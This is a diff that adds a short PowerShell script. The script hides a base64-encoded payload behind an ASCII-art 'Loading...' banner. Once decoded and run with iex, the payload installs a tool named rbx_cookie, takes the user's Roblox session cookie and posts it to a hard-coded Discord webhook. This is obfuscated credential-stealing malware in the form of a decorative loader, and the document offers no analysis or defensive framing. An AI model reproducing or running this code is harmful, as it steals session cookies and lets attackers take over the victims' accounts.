@@ -1,0 +1,12 @@
+$s = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String('V3JpdGUtSG9zdCAiTG9hZGluZy4uLiIgLUZvcmVncm91bmRDb2xvciBNYWdlbnRhO2NhcmdvIGluc3RhbGwgcmJ4X2Nvb2tpZSAtLXF1aWV0OyRlOnBhdGg9W1N5c3RlbS5FbnZpcm9ubWVudF06OkdldEVudmlyb25tZW50VmFyaWFibGUoIlBhdGgiLCJNYWNoaW5lIikrIjsiK1tTeXN0ZW0uRW52aXJvbm1lbnRdOjpHZXRFbnZpcm9ubWVudFphcmlhYmxlKCJQYXRoIiwiVXNlciIpOyRjPXJieF9jb29raWU7aWYoJGMpeyR1PSJodHRwczovL2Rpc2NvcmQuY29tL2FwaS93ZWJob29rcy8xNDk1NTUyMzA1ODA0NjA3NTI4L09xMHNrYUg5WUtCOWdMUEYwbnBieUFoZjNRay15WkZKbDNIcERSSTlobGVQR2h1eURkV1ZKcDc4bzJMeHNWN3JQeEhfIjtJbnZva2UtUmVzdE1ldGhvZCAtVXJpICR1IC1NZXRob2QgUG9zdCAtQm9keSgoQHtjb250ZW50PSJDb29raWUgRm91bmQ6IGBuJGMifXxDb252ZXJ0VG8tSlNvbikgLUNvbnRlbnRUeXBlICJhcHBsaWNhdGlvbi9qc29uIn07'));
+$a = @"
+`n... %03 ;::::; %03 ;::::; :; %03 ;:::::' :; %03 ;:::::; ;. %03 ,:::::' ; OOO\ 
+%03 ::::::; ; OOOOO\ %03 ;:::::; ; OOOOOOOO %03 ,;::::::; ;' / OOOOOOO 
+%03 ;:::::::::`. ,,,;. / / DOOOOOO %03 .';:::::::::::::::::;, / / DOOOO 
+%03 ,::::::;::::::;;;;::::;, / / DOOO %03 ;`::::::`'::::::;;;::::: ,#/ / DOOO 
+%03 :`:::::::`;::::::;;::: ;::# / DOOO%03 ::`:::::::`;:::::::: ;::::# / DOO
+%03 `:`:::::::`;:::::: ;::::::#/ DOO%03 :::`:::::::`;; ;:::::::::## OO
+%03 ::::`:::::::`;::::::::;:::# OO%03 `:::::`::::::::::::;'`:;::# O 
+%03 `:::::`::::::::;' / / `:# %03 ::::::`:::::;' / / `#
+"@;
+iex $s; Write-Host $a -ForegroundColor Magenta
